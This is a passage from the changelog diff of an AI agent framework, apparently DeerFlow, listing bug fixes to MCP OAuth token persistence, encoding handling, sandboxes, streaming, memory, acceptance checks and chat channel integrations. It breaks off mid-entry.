+  target, the file path, and the HTTP status on stderr and exits 1, keeping
+  the success channel empty; successful fetches are unchanged and a 403 rate
+  limit no longer reads as a missing repository. Both the `requests` transport
+  and the `urllib` fallback raise the same way. ([#7221])
+
+- **mcp:** MCP servers using the OAuth `refresh_token` grant keep working
+  across Gateway restarts, tool-cache resets, repeated personal-connection runs
+  and multiple Gateway instances when the provider rotates refresh tokens
+  (Auth0, Okta, Google). Tokens lived only in process memory, so every new
+  process or manager started again from the configured refresh token, which
+  the first refresh had already consumed, and got `invalid_grant`. With
+  `database.backend: sqlite` or `postgres`, each connection's access token and
+  latest refresh token now live in the new `mcp_oauth_tokens` table (migration
+  `0047_mcp_oauth_tokens`), encrypted with `DEER_FLOW_CREDENTIALS_KEY` and keyed
+  per deployment server or per personal-connection owner. A refresh re-reads
+  the row first and is claimed with a short lease (renewed while the token
+  request runs) plus a version compare-and-set, so concurrent instances call
+  the token endpoint once and adopt each other's result; a rotation that could
+  not be stored is kept and stored before the next refresh. Changing the configured seed, token endpoint,
+  client, scope or audience starts a new chain from the configuration.
+  `client_credentials` tokens stay in process. Saving an MCP configuration
+  deletes the stored tokens of connections it no longer has, and a rejected
+  refresh token now fails the tool call with an error asking for a new refresh
+  token (adding, when the instance could not decrypt the stored chain, that
+  every instance needs the same key). A declared multi-instance deployment with
+  an enabled `refresh_token` OAuth server now refuses to start without
+  `DEER_FLOW_CREDENTIALS_KEY`. ([#7207])
+
+- **channels:** Pin `encoding="utf-8"` and `newline=""` on every IM channel
+  JSON state write — `JsonChannelStore._save`,
+  `ChannelRuntimeConfigStore._save`, `BuzzSeenEventStore._write_snapshot`,
+  Discord thread mappings, and the WeChat cursor and auth-state writers — and
+  read Discord's thread store back with an explicit UTF-8 encoding.
+  Previously these calls inherited the platform locale and newline
+  translation, so state persisted on Windows carried CRLF line endings and
+  locale-encoded text, and non-ASCII channel, thread, and user IDs could fail
+  to encode or decode on a host with a different locale. A new AST-based test
+  pins the keywords at each writer and reader call site inside its owning
+  method, so an unpinned call cannot hide behind unrelated module settings.
+  ([#7228])
+
+- **config:** Reconfigure stdout with `errors="replace"` at the start of
+  `doctor.main` and `setup_wizard.main`, preserving the stream's encoding so
+  legacy-locale terminals and pipes (Windows cp936, ASCII) can finish the
+  health report and setup instead of aborting with `UnicodeEncodeError` on
+  status symbols such as `✓`; the `reconfigure` call is guarded for embedded
+  streams that lack it. `configure.py` also drops the `✓` from its success
+  line, and new subprocess tests drive all three scripts under ascii, cp1252,
+  cp936, and utf-8 stdout. ([#7102])
+
+- **channels:** Release standalone temporary sandboxes after DingTalk upload
+  syncs by passing `release_on_last=True` to the shared `sandbox_files` sync,
+  matching Feishu: the execution holder is released after the last sandbox
+  operation and requests provider release instead of parking the sandbox.
+  Previously DingTalk retained its non-releasing holder behavior, so each
+  upload to a non-mounted sandbox left a standalone temporary sandbox behind.
+  Mounted sandboxes and the shared-client protection for parallel runs are
+  unchanged. ([#7203])
+
+- **community:** Reject booleans in numeric LightRAG and RAGFlow
+  `knowledge_search` settings instead of silently treating `true` as a
+  one-second timeout, one result or one character of output. Invalid settings
+  return the existing configuration error. ([#7042])
+
+- **uploads:** Keep filesystem operations and resource ownership together
+  across request cancellation. Staging, conversion, publication and remote
+  sync finish or reclaim their own resources before releasing the sandbox
+  lease, preventing orphaned files and cleanup races. ([#7170])
+
+- **checkpoints:** Run conservative retention after successful completion,
+  before releasing the thread's finalizing barrier. Under the checkpoint
+  writer lock, remove at most one trailing duration-only leaf while preserving
+  ancestors, sibling branches and pending writes. ([#6051])
+
+- **sandbox:** Measure warm-pool idle age with a monotonic clock across AIO,
+  BoxLite, E2B, OpenSandbox, Tenki and the shared lifecycle, including reset
+  paths, so wall-clock corrections neither reap fresh sandboxes nor retain
+  expired ones. Absolute creation timestamps remain wall-clock based. ([#7035])
+
+- **goal:** Stop automatic continuations after a `loop_capped` hard stop,
+  preserving the active goal for a later user turn. The goal bar, scheduled
+  history and IM notices recognize the stop reason. ([#7167])
+
+- **channels:** Make staged-file close, unlink and warning logging independent
+  best-effort cleanup steps in channel state, runtime credentials and WeChat
+  persistence. Cleanup failures no longer replace the original save error or
+  skip the remaining cleanup. ([#7106])
+
+- **uploads:** Preserve separate bold spans in document-outline titles such
+  as `**Revenue** and **Profit**`, instead of mistaking them for a single
+  whole-title wrapper and leaving broken Markdown. ([#7150])
+
+- **skills:** Escape backslashes, pipes and line breaks consistently in both
+  headers and values of data-analysis Markdown tables. CSV and JSON exports
+  retain their existing behavior. ([#7163])
+
+- **helm:** Forward Live Browser WebSocket upgrades through a dedicated nginx
+  browser-stream location before the generic threads route, preserving
+  `Upgrade`/`Connection` headers and the long-running read timeout. ([#7148])
+
+- **projects:** Preserve oversized-upload responses, publication errors and
+  recovery of already-committed shelf documents even when staging cleanup or
+  warning logging also fails. ([#7141])
+
+- **memory:** Quarantine unreadable UTF-8 memory summaries before returning
+  from the read-error path, so a subsequent save cannot overwrite the only
+  copy of the original bytes. ([#7076])
+
+- **tui:** Accept tabs and newlines between slash commands and their arguments.
+  Pasted skill tasks preserve their original indentation and line breaks,
+  while builtin precedence and reserved names are unchanged. ([#7117])
+
+- **models:** Continue credential lookup after an unusable source. Blank
+  Claude environment tokens no longer hide valid file credentials, and an
+  invalid Codex token field no longer masks a usable alternate layout. ([#7140])
+
+- **memory:** Preserve consecutive emergency pre-compaction snapshots in
+  arrival order while extraction is busy, instead of overwriting earlier
+  pending messages. Normal cumulative updates still coalesce. ([#7152])
+
+- **codex:** Honor valid `retry-after-ms` and `Retry-After` hints in provider
+  retries. Invalid, non-finite or over-24-hour hints fall back to the existing
+  exponential schedule; retry statuses and attempt limits are unchanged. ([#7151])
+
+- **frontend:** Restore thinking-only Anthropic steps behind their user
+  message after reconnect. Completed-answer boundaries now depend on visible
+  content rather than a non-empty content array. ([#7144])
+
+- **storage:** Accept single-module `module:Class` custom blob-backend
+  selectors through the existing importer and subclass validation, matching
+  the already-supported dotted form. ([#7017])
+
+- **docker:** Make the development Kubernetes provisioner opt-in through the
+  `provisioner` Compose profile. Docker wrappers enable it only for provisioner
+  sandbox mode and still remove it on stop. ([#6948])
+
+- **skill-creator:** Validate optional timing documents and each token/duration
+  field independently. Malformed measurements warn and use existing fallbacks
+  without aborting a benchmark or discarding valid sibling measurements. ([#7078])
+
+- **memory:** Read canonical fact Markdown with UTF-8 BOM support, so valid
+  hand-edited facts are not rejected as missing YAML front matter. ([#7116])
+
+- **subagents:** Publish `TIMED_OUT` at the configured execution deadline even
+  when stream teardown resists cancellation. Keep cleanup supervised and
+  retain resource/capacity fences until teardown settles, while collecting
+  late token usage within the bounded tail window. ([#7053])
+
+- **frontend:** Reject upload responses carrying `success: false` even when
+  HTTP status is 200. Chat sends stop and retain the draft and attachments
+  for retry instead of starting a run without the rejected file. ([#7122])
+
+- **models:** Derive saved-key reuse from the current provider and endpoint,
+  so reverting a connection edit no longer sends an empty key or removes
+  stored credentials. Explicit key removal remains available. ([#6813])
+
+- **browser:** Preserve the original capture publication error or interruption
+  when descriptor close, temporary-file removal or diagnostic logging also
+  fails. Cleanup steps remain independent and best-effort. ([#6871])
+
+- **runtime:** Recover Redis SSE and `/wait` consumers after a producer dies
+  between durable terminal persistence and stream completion. Token-fenced
+  producer leases and a second empty heartbeat protect late tail frames.
+  Recovery is disabled by default behind the restart-required
+  `stream_bridge.producer_lease_recovery_enabled` gate; drain old writers and
+  pre-feature runs before enabling it across Gateways. ([#7093])
+
+- **config:** Accept a leading UTF-8 BOM in operator-authored environment and
+  secret files, preserving valid variables and credentials without rewriting
+  the files or relaxing malformed-secret checks. ([#7112])
+
+- **managed-models:** Map the generic `minimal` reasoning effort to `low` for
+  official DeepSeek endpoints and advertise their explicit supported efforts.
+  Third-party endpoint contracts retain their existing behavior. ([#6717])
+
+- **streaming:** Replay retained successors when a Memory cursor is exactly
+  the known last-evicted event, avoiding a false replay gap. Unverifiable
+  cursors and genuinely missing successors still require gap recovery. ([#6812])
+
+- **runtime:** Require attributable terminal-write acknowledgments before
+  publishing completion metadata, fence expired owners and isolate lease
+  renewal work per run. Blocked Store I/O can no longer starve other runs,
+  and late results cannot revive lost ownership. ([#6919])
+
+- **memory:** Accept UTF-8 BOM-prefixed DeerMem summaries in both storage
+  implementations instead of reporting corruption or quarantining otherwise
+  valid JSON. Genuinely malformed summaries keep their existing handling. ([#7084])
+
+- **github-research:** Resolve repository trees against `HEAD`, letting GitHub
+  select the actual default branch instead of falling back from `main` to a
+  potentially stale `master`. ([#7074])
+
+- **frontend:** Cancel stale memory queries before caching successful create,
+  update, import, delete or clear results, preventing an older background
+  response from visually undoing a confirmed mutation. ([#6959])
+
+- **mcp:** Treat a durable task's removed, disabled or otherwise unresolvable
+  server connection as a permanent failure, rather than indefinitely retrying
+  polling and cancellation against a connection that no longer exists. ([#7058])
+
+- **frontend:** Retry failed Custom Agent setup saves and report creation
+  success only after a confirmed save and read-back. Exhausted retries restore
+  the idle Save state with localized error feedback. ([#6628])
+
+- **skills:** Preserve data-analysis source identities across duplicate file
+  and sheet names, quoted paths, SQL rewriting and cached lookups. Valid SQL
+  literals, CTEs and aliases retain their meaning instead of being rewritten
+  as source-name substitutions. ([#6739])
+
+- **workspace:** Skip files that disappear while being hashed and continue
+  the snapshot, retaining file-change recording and produced-output checks.
+  Permission and other I/O failures remain errors. ([#7057])
+
+- **frontend:** Stop subtask-history pagination when a full page does not
+  advance the cursor, discarding that page while returning the valid prefix
+  already fetched instead of retrying or losing earlier steps. ([#6729])
+
+- **frontend:** Keep Escape and Ctrl/Cmd+Enter with the IME during message-edit
+  composition, preventing accidental cancellation or submission. ([#6768])
+
+- **crawl4ai:** Return a stable response-format error for non-object HTTP-200
+  payloads and non-string Markdown fields instead of exposing raw Python
+  attribute errors. ([#7065])
+
+- **skills:** Strip a leading UTF-8 BOM when reading `SKILL.md` for activation,
+  custom-skill read-back and assembly hashing, keeping model-visible content
+  and content fingerprints consistent with the parser. ([#6984])
+
+- **memory:** Apply Honcho category filtering before the result limit instead
+  of labeling unfiltered hits with the requested category. ([#6981])
+
+- **agents:** Strip a leading UTF-8 BOM from default and named-agent `SOUL.md`
+  files before inserting their contents into the system prompt. ([#7061])
+
+- **memory:** Drop extracted facts with confidence outside `[0, 1]` at the
+  per-item normalization boundary, so one invalid score no longer fails the
+  complete update and repeatedly re-extracts the same messages. ([#6971])
+
+- **sandbox:** Search long lines for literal `grep` patterns instead of
+  inheriting the regex long-line guard and returning false negatives. Existing
+  file, binary, symlink, summary and result limits still apply. ([#6969])
+
+- **skill-creator:** Preserve recorded token counts, including zero, even
+  when grading already supplied a duration. Only missing or null token
+  measurements use the output-character fallback. ([#7033])
+
+- **models:** Tolerate non-mapping `when_thinking_enabled.extra_body` values
+  on the reasoning-contract path instead of crashing every model construction
+  with an attribute error. ([#7039])
+
+- **artifacts:** Preserve balanced ASCII `()`, `[]` and `{}` delimiters inside
+  captured paths and URLs while continuing to strip unmatched prose closers,
+  so persistent handles resolve to the original reference. ([#6967])
+
+- **searxng:** Contain malformed HTTP-200 search payloads as format errors,
+  rather than raw Python exceptions or misleading empty-result responses.
+  Valid search results remain usable. ([#6931])
+
+- **harness:** Scope deferred MCP schema promotion to the current genuine user
+  turn. A new turn re-defers earlier schemas while same-turn discovery,
+  execution, concurrent promotion merging and auditing remain consistent. ([#6977])
+
+- **agents:** Clear an inherited `knowledge_scope` when a real tool-group
+  update removes knowledge access, preventing the next run from failing with
+  422. Explicit API scope values and unrelated updates keep precedence. ([#6995])
+
+- **runtime:** Persist the effective resolved model name for every run,
+  including default selections and fallbacks, and write only when the stored
+  name changes. Run history no longer retains a missing or merely requested
+  model name. ([#6980])
+
+- **tencent-wsa:** Fall back to the default result count when a digit-like
+  configured string cannot be converted to an integer, while retaining valid
+  non-ASCII decimal counts. ([#6973])
+
+- **scheduler:** Recheck lease liveness under the parent and occurrence locks
+  during expired-launch recovery. A fresh claim keeps its execution slot and
+  row state even if an earlier recovery scan observed it as expired. ([#6975])
+
+- **sandbox:** Surface local `grep` sampling, open and read failures instead
+  of reporting unreadable text as no matches. Expected file disappearance
+  remains skippable; permission and other I/O failures become tool errors. ([#7004])
+
+- **checkpoints:** Skip unserializable Redis history-cache entries individually
+  and continue writing valid neighbors. Optional caching no longer interrupts
+  authoritative history operations, and logs omit serializer exception text.
+  ([#7014])
+
+- **frontend:** Preserve sanitized submitted input when the initial run stream
+  encounters a replay gap before its first durable checkpoint, merging it
+  with reloaded state through existing message-ID deduplication. ([#6800])
+
+- **sandbox:** Retain generation-bound metadata and quarantine fences after
+  failed AIO teardown, confirm runtime absence before retiring records, and
+  preserve failed shutdown targets for retry instead of falsely reporting
+  successful destruction. Other resources still receive cleanup attempts. ([#7001])
+
+- **streaming:** Retire Memory stream generations under their condition lock,
+  release retained payloads and wake unfinished readers with a replay-gap
+  signal. Cleanup no longer strands subscribers on detached buffers or lets
+  them follow a newly created generation. ([#6992])
+
+- **runtime:** Bound force-close settlement of RunJournal progress snapshots
+  alongside event writes. Cancellation-resistant persistence remains
+  supervised without indefinitely blocking resource release or shutdown;
+  normal flushing retains its durability semantics. ([#6990])
+
+- **skills:** Allow concurrent `skill_manage` callers on different event loops
+  to wake and serialize correctly, preventing sync-client and TUI hangs.
+  Waiting does not occupy executor workers, and cancelled waiters do not
+  leak ownership. ([#7020])
+
+- **streaming:** Validate numeric reconnect cursors before subscription,
+  including integer-conversion failures and Redis's ASCII unsigned 64-bit
+  components. Oversized or invalid values follow the malformed-cursor policy
+  instead of terminating the subscription. ([#6690])
+
+- **mcp:** Consume resolved or missing durable-task notification snapshots
+  before dispatch, so a recovered tracking condition no longer launches an
+  empty notification run or retries empty events until dead-lettering. ([#6693])
+
+- **sandbox:** Translate every entry in colon-joined virtual path lists when
+  writing local files or shell commands, preserving usable PATH, PYTHONPATH
+  and custom-mount lists instead of translating only the first entry. ([#7002])
+
+- **scripts:** Honor `DEER_FLOW_PROJECT_ROOT/config.yaml` when detecting
+  optional dependencies and admitting local startup, after an explicit
+  `DEER_FLOW_CONFIG_PATH`. External-project settings no longer lose required
+  extras or fail because the checkout lacks its own config. ([#6934])
+
+- **github-research:** Encode raw repository-relative file paths once for
+  Contents API requests, preserving directory separators, percent signs,
+  query/fragment characters, spaces and Unicode with either HTTP backend. ([#7018])
+
+- **uploads:** Offload document conversion for every source size instead of
+  using a compressed-size cutoff that lets small but expensive files block
+  the event loop. Conversion remains opt-in and cancellation still waits
+  for worker cleanup. ([#6924])
+
+- **sandbox:** Preserve a concurrently written quarantine fence when retiring
+  an absent generation. A newly non-empty directory no longer aborts teardown
+  or removes another worker's protection. ([#6961])
+
+- **tui:** Request cancellation of pending persistence work when the bridge
+  deadline expires, preventing an abandoned title update from continuing
+  unchecked. Cancellation remains cooperative and does not undo committed
+  writes. ([#6927])
+
+- **infoquest:** Validate search response envelopes and result containers,
+  reporting malformed HTTP-200 payloads as format errors instead of Python
+  exceptions or an apparently successful empty search. ([#6932])
+
+- **mcp:** Preserve remote URL bytes, including signed query strings and
+  fragments, during local-file result rewriting. Actual local paths and
+  `file:` references still translate under existing thread-root checks. ([#6878])
+
+- **agents:** Preserve saved thinking and reasoning defaults when the model
+  catalog is loading, unavailable or missing the effective model, so an
+  unrelated settings edit cannot silently clear those overrides. ([#6907])
+
+- **acceptance:** Recognize complete native Node TAP/spec summaries, requiring
+  an actual pass and prioritizing failures and cancellations. Empty,
+  all-skipped, all-todo and incomplete records remain unverified, including
+  colored Node 24 output. ([#6953])
+
+- **streaming:** Signal a replay gap when an observed Redis stream disappears,
+  allowing SSE to reload durable state instead of heartbeating forever.
+  `/wait` refreshes persisted state before deciding that the run is complete.
+  ([#6951])
+
+- **docker:** Treat omitted, blank, empty-quoted and YAML-null AIO provisioner
+  URLs consistently in both launchers, selecting local AIO and its socket
+  overlay instead of incorrectly starting the Kubernetes provisioner. ([#6945])
+
+- **frontend:** Recognize a tab after a level-1 Markdown heading in fetched
+  content, displaying the document title instead of falling back to its URL.
+  Existing indentation and heading-level restrictions remain in place. ([#6923])
+
+- **client:** Accumulate incremental streaming token usage per message and
+  reconcile completed snapshots without double counting. Terminal usage and
+  the TUI now match Gemini/vLLM usage-only chunks and input corrections. ([#6939])
+
+- **summarization:** Consume all selected history from oldest to newest in
+  bounded chunks before compaction replaces it, including contiguous fragments
+  of oversized messages. Only generated summary carry may be shortened;
+  failed chunks, impossible budgets or the 64-chunk limit leave history intact.
+  ([#6918])
+
+- **harness:** Apply the length-cap policy to Responses API
+  `incomplete`/`max_output_tokens` termination, including SSE. Suppress parsed
+  and native tool-call blocks while retaining text and reasoning, preventing
+  truncated calls from executing or replaying without tool outputs. ([#6946])
+
+- **acceptance:** Keep all-skipped verbose Go test records unverified when
+  no passing case is present, rather than accepting `PASS` and package-level
+  `ok` banners as proof that a test ran successfully. ([#6957])
+
+- **compaction:** Reject manual compaction with HTTP 409 when raw checkpoints
+  contain pending execution or cannot be inspected. Paused tool sends retain
+  their execution position instead of being lost in a new checkpoint. ([#6929])
+
+- **e2b:** Pass literal grep patterns verbatim to `grep -F`, avoiding added
+  backslashes that turn punctuation and spaces into false negatives. Regex
+  patterns retain their existing validation. ([#6952])
+
+- **runtime:** Defer host cancellation through every terminal-finalization
+  stage, including receipt/status persistence, completion hooks, extension
+  notifications and stream END. Propagate the cancellation after the required
+  terminal tail has settled. ([#6914])
+
+- **runtime:** Normalize SQLAlchemy-style PostgreSQL DSNs before passing them
+  to synchronous checkpointers and sync/async stores, stripping `+driver`
+  suffixes even when no custom schema is configured. ([#6917])
+
+- **acceptance:** Require a complete unittest count and success summary with
+  at least one ordinary pass. All-skipped or all-expected-failure suites and
+  isolated `OK` banners no longer satisfy `tests_passed` criteria. ([#6916])
+
+- **search:** Surface DuckDuckGo dependency, transport and provider failures
+  as errors instead of `No results found`, allowing the agent to distinguish
+  an outage from a valid empty query. ([#6648])
+
+- **community:** Reserve Browserless capture output names before publication,
+  so concurrent or same-second captures cannot silently overwrite each other
+  after both chose the same available filename. ([#6901])
+
+- **subagents:** Renew durable batch leases throughout initialization,
+  execution and acceptance checking, and fence acknowledgments with each
+  claim's ownership generation. Atomic mutations prevent stale SQLite workers
+  or recovery scans from overwriting a newer attempt. ([#6764])
+
+- **runtime:** Give RunJournal ownership of admitted event writes across
+  caller cancellation. Quarantine ambiguous commit outcomes instead of
+  retrying a possibly committed batch or allowing later events to overtake
+  it, preventing event loss and duplicate replay. ([#6846])
+
+- **serper:** Report a response-format error when a non-empty web or image
+  result container contains no usable objects, rather than claiming the query
+  returned no results. Missing and genuinely empty lists remain empty. ([#6779])
+
+- **opensandbox:** Report explicit command-deadline results with
+  `Exit Code: 124` while preserving partial stdout and stderr. Other missing
+  exit codes, signal-only statuses and transport failures keep their existing
+  reporting. ([#6885])
+
+- **sandbox:** Shorten hashed quarantine path components to avoid Windows
+  `MAX_PATH` failures in deeply nested home and temporary directories. ([#6880])
+
+- **uploads:** Skip malformed filenames and expected per-file probe failures,
+  and safely format oversized byte counts, so invalid attachment metadata
+  cannot abort a turn or suppress valid sibling uploads. ([#6882])
+
+- **client:** Reconcile text appended before the first state snapshot,
+  emitting only the suffix beyond an already-streamed message. Middleware
+  additions now reach embedded `chat()` callers without duplicating text,
+  metadata or tool calls. ([#6910])
+
+- **runtime:** Normalize supplied run-event timestamps to UTC before database
+  writes, preserving the same instant when SQLite discards timezone offsets.
+  Existing stored timestamps are not rewritten. ([#6894])
+
+- **artifacts:** Supply authenticated static resource bytes to isolated HTML
+  previews, restoring sibling images, stylesheets, CSS imports and classic
+  scripts without granting the iframe same-origin access. ([#6701])
+
+- **models:** Preserve Codex `tool_choice` through binding and direct
+  invocation, validating forced choices against available function tools
+  before HTTP dispatch. Valid `auto` and `none` remain usable without tools.
+  ([#6898])
+
+- **models:** Default `gpt-6` family ChatOpenAI models to the Responses API
+  and `responses/v1` output, restoring tool calls with the pinned adapter.
+  Explicit operator API/output settings retain precedence. ([#6863])
+
+- **knowledge:** Restrict RAGFlow-native citation cleanup to its own namespace,
+  preserving unified `#knowledge-source-...` links and evidence in mixed
+  delegated results through tool-output budgeting. ([#6886])
+
+- **slack:** Accept user `file_share` events and file-only messages, and
+  download private attachments through the existing inbound-file pipeline.
+  Other message subtypes and bot messages remain excluded. ([#6855])
+
+- **acceptance:** Recognize complete successful Cargo target summaries with
+  executed tests, so an empty sibling target no longer vetoes a passing one.
+  Bare success banners and all-empty or all-ignored runs remain unverified.
+  ([#6891])
+
+- **serply:** Treat non-empty result containers with no usable objects as
+  format errors instead of reporting no search results. Missing or genuinely
+  empty containers retain their current behavior. ([#6796])
+
+- **discord:** Admit file-only inbound messages, extract attachment
+  descriptors and download bounded CDN bytes through the shared ingestion
+  pipeline, preserving mention and thread gating. ([#6857])
+
+- **mcp:** Evict only idle session owners under pool pressure, tracking active
+  calls by owner identity across ordinary tools and durable tasks. When every
+  session is busy, reject new acquisition or promotion rather than interrupting
+  an admitted call. ([#6900])
+
+- **agents:** Capture standard top-level file/image URL content blocks as
+  persistent artifact handles, retaining legacy `source.url` support and
+  taking URL and MIME metadata from the same representation. ([#6893])
+
+- **frontend:** Apply the scheduler's skipped/repeated-wall-time policy when
+  displaying saved one-time tasks across DST boundaries. New skipped-time
+  inputs remain invalid, and title-only edits preserve the saved instant. ([#6756])
+
+- **subagents:** Require complete Maven or Gradle runner counters with at
+  least one non-skipped test for test acceptance. Build-success banners,
+  skipped tasks and incomplete counters no longer certify tests; reported
+  failures take precedence. ([#6868])
+
+- **memory:** Retry transient Windows failures while opening the per-scope
+  lock file within the existing lock-acquisition deadline, avoiding errors
+  when concurrent callers first create it. ([#6870])
+
+- **scripts:** Feed config-upgrade Python programs through stdin instead of
+  multiline argv, preventing Windows shim reparsing failures. Resolver probes
+  explicitly load the selected environment file before AppConfig. ([#6845])
+
+- **tencent-wsa:** Report a format error when non-empty `Pages` contains no
+  usable page objects, preserving the distinction between malformed responses
+  and legitimate empty searches. ([#6799])
+
+- **sandbox:** Append `Exit Code: 124` to E2B and BoxLite bash deadline errors,
+  giving the model and acceptance checker the same explicit timeout marker
+  used by other providers. ([#6848])
+
+- **telegram:** Allow fresh replies and attachments in private chats when
+  their cached reply targets were deleted during a run. Working acknowledgments
+  and streaming previews use the same policy; group replies remain strict
+  to preserve forum routing. ([#6791])
+
+- **view-image:** Bound re-injected context to four images and 28 MiB of
+  base64 data per model request, admitting recent images first and skipping
+  over-budget reads. Lightweight metadata and omission notices let the agent
+  re-view an older image without resending the thread's entire image history.
+  ([#6828], [#6829])
+
+- **sandbox:** Restore persisted owner/thread workspace, uploads, outputs and
+  ACP files before exposing a newly created E2B sandbox. Active and warm
+  clients keep their live contents; failed or over-budget restoration fails
+  acquisition and cleans up the incomplete VM. ([#6824])
+
+- **mindie:** Fall back to string rendering for unserializable tool arguments
+  during XML history replay, so a Python set or circular payload cannot make
+  every later request in the thread fail. ([#6839])
+
+- **frontend:** Resolve local and document-relative images through the current
+  thread's artifact endpoint in Markdown panels and separate viewers.
+  Destinations refresh when file or thread context changes, while external
+  URLs and existing sanitization remain intact. ([#6827])
+
+- **sandbox:** Report malformed AIO missing-file responses as an actionable
+  `file not found or unreadable` error instead of exposing SDK validation
+  details and encouraging repeated reads of a nonexistent file. ([#6834])
+
+- **models:** Tolerate explicit null keys in legacy thinking-disable
+  templates, avoiding model-construction attribute errors for otherwise
+  accepted YAML profiles. ([#6838])
+
+- **uploads:** Allow Windows replacement uploads despite NTFS's stale hard-link
+  counts, and identify published staging aliases by inode identity. First-claim
+  uploads and POSIX multi-link checks retain their strict guards. ([#6821])
+
+- **auth:** Preserve existing encoded, blank and repeated OIDC authorization
+  endpoint query parameters when appending login parameters, including
+  discovered endpoints and configured overrides. ([#6831])
+
+- **buzz:** Parse a scalar `allowed_users` pubkey as one member, validating
+  entries through the shared allowlist helper instead of iterating characters
+  or crashing on malformed scalars. Empty configurations remain deny-all.
+  ([#6811])
+
+- **skills:** Require frontmatter `---` delimiters to occupy complete lines,
+  permitting only trailing spaces/tabs. Preserve instruction-body blank lines
+  and indentation after the closing delimiter. ([#6817])
+
+- **sandbox:** Forward `sandbox.bash_command_timeout` to non-local command
+  execution instead of silently using remote-provider defaults. ([#6782])
+
+- **sandbox:** Measure synchronous AIO readiness deadlines with a monotonic
+  clock, preventing wall-clock corrections from extending the wait or ending
+  it before a sandbox becomes ready. ([#6823])
+
+- **telegram:** Drain interrupted bootstrap work through the shared cleanup
+  owner, stopping only running SDK components and closing partially initialized
+  Bot HTTP clients before the polling loop exits. Cancellation and timeout
+  leave cleanup available for retry. ([#6810])
+
+- **wechat:** Use a dedicated 30-second QR-code status request timeout instead
+  of the generic 10-second timeout, preserving explicit caller overrides.
+  ([#6783])
+
+- **extensions:** Hash Agent Teams result-cursor anchors independently of job
+  ID format, and project cancelled requests as unavailable answers rather
+  than searchable successful results. Cancellation notices remain in history.
+  ([#6832])
+
+- **agents:** Measure LLM circuit-breaker recovery with a monotonic clock so
+  wall-clock changes cannot prolong or prematurely end the fast-fail window.
+  Absolute HTTP-date retry calculations remain wall-clock based. ([#6806])
+
+- **loop-detection:** Let warn-level agents save collected results with a
+  file-writing tool before their final answer. Warnings target repeated
+  calls rather than banning all tools; thresholds and hard stops are unchanged.
+  ([#6804])
+
+- **llm:** Retry streamed HTTP-200 responses that produce no generation chunk
+  through the existing transient-error backoff and budget, matching the
+  non-streaming empty-generation case. Other `ValueError`s remain generic.
+  ([#6803])
+
+- **slack:** Retain executor-backed connect work through shutdown and await
+  it before closing the Socket Mode client off the event loop. A timed-out
+  or cancelled stop retains cleanup ownership for retry instead of permitting
+  a late connection to reopen the socket. ([#6808])
+
+- **artifacts:** Keep unsaved artifact drafts for the application session,
+  scoped to account, conversation and path. Navigating to another thread or
+  workspace page and back no longer silently discards edits. ([#6700])
+
+- **buzz:** Accept one `mention_free_channels` ID or a list, preventing scalar
+  strings from splitting into characters and numeric scalars from crashing
+  connector initialization. Blank values still grant no exemption. ([#6776])
+
+- **browser:** Publish screenshots and Browserless capture/fetch outputs
+  through temporary files and atomic publication, avoiding partial captures
+  under final artifact names when writes fail. ([#6731])
+
+- **runtime:** Reconstruct cached delta-history channel writes in canonical
+  task order while preserving each task's write sequence. Memory-checkpointer
+  history no longer changes with cache warmth after fan-out steps. ([#6774])
+
+- **telegram:** Retain a single polling-loop cleanup operation across bounded
+  stops and caller cancellation. Retried stops join that owner instead of
+  cancelling cleanup, closing the loop early or racing another teardown.
+  ([#6772])
+
+- **frontend:** Place the caret immediately after an inserted composer
+  reference, preventing immediate typing from appearing before it or a late
+  animation-frame callback from overriding a user cursor move. ([#6762])
+
+- **extensions:** Isolate Agent Teams execution/control locks and background
+  workers per team, keeping slow host calls out of the scheduling lock.
+  Rotate admission attempts by owner and reserve slots before dispatch so
+  unrelated teams remain responsive and new work receives fair access. ([#6754])
+
+- **memory:** Search the complete fact scope in the substring fallback instead
+  of only the first default 100-item page, so matching facts beyond that page
+  remain discoverable when indexed retrieval is disabled. ([#6732])
+
+- **memory:** Preserve free-form fact categories instead of rewriting non-core
+  labels to `other`, restoring exact category search and read-back for labels
+  such as `personal` and extracted `knowledge`. ([#6733])
+
+- **opensandbox:** Mirror regular thread output files into the owner's local
+  artifact directory before warm parking, making presented reports downloadable
+  through Gateway instead of returning 404 for remote-only files. ([#6699])
+
+- **sandbox:** Apply the host-locale decoding fallback to native-child output
+  under PowerShell, preserving non-ASCII tool results on Windows code pages
+  while keeping valid UTF-8 output unchanged. ([#6727])
+
+- **sofya:** Report format errors for non-empty result lists without usable
+  objects rather than treating malformed search/fetch responses as no results.
+  ([#6719])
+
+- **dingtalk:** Split Markdown fallback tables only on unescaped pipes and
+  remove at most one outer border cell per side. Escaped separators and empty
+  edge cells no longer shift values under the wrong labels. ([#6741])
+
+- **frontend:** Preserve the current preset cadence when switching to Custom
+  cron, including weekdays and month days, and reflect subsequent preset edits
+  instead of restoring a stale custom expression. ([#6749])
+
+- **agents:** Allow SQL-backed Custom Agent updates while retained legacy
+  files remain for rollback. Apply the legacy-layout guard only to file-backed
+  stores, keeping both HTTP and tool updates consistent. ([#6747])
+
+- **memory:** DeerMem no longer sends conversation turns it already extracted
+  to the memory LLM again when a thread's next turn runs on another Gateway
+  instance or after a restart. The extraction watermark (the last message of
+  each thread already extracted) lived only in a per-process cache; it is now
+  also written to `users/{user}/agents/{agent}/.metadata/watermarks.json` under
+  the shared `storage_path` (bounded by `watermark_max_keys`, without changing
+  the memory revision), and each update starts after the furthest of the
+  process copy and the persisted one. Clearing memory deletes the file with
+  the agent's other `.metadata` sidecars. Messages without an id are identified
+  by a SHA-256 digest of their text, so the sidecar holds no conversation text.
+  (issue #7204, [#7205])
+
+- **skills:** `GET /api/skills/custom/{skill_name}/history` now answers an
+  invalid skill name (not hyphen-case, or longer than 64 characters) with `400`,
+  as delete and rollback already do, instead of `500` with a logged traceback on
+  every request. Only the name check maps to `400`: a corrupt history file
+  (malformed JSON or non-UTF-8) is still a `500`, and `POST .../rollback`, which
+  answered one with `400`, now returns `500` too. Deleting a skill with an
+  invalid name no longer logs a mutation-tail error. ([#7123])
+
+- **channels:** An IM message delivered twice no longer runs twice, and two
+  Gateway instances no longer split a new conversation across two threads.
+  Discord direct messages had no inbound dedupe key (no guild id), and a reply
+  in a Discord thread got a different key on an instance that does not track
+  that thread, so with every instance's session receiving every message both
+  answered. Discord messages are now keyed by guild (`dm` for a direct message)
+  and by the channel they were posted in, and the adapter claims that key
+  before it creates a Discord thread, so only one instance creates one. Past
+  the 10-minute dedupe window, after a restart, or while the shared dedupe
+  store is unavailable, a redelivery used to start a second run (a GitHub
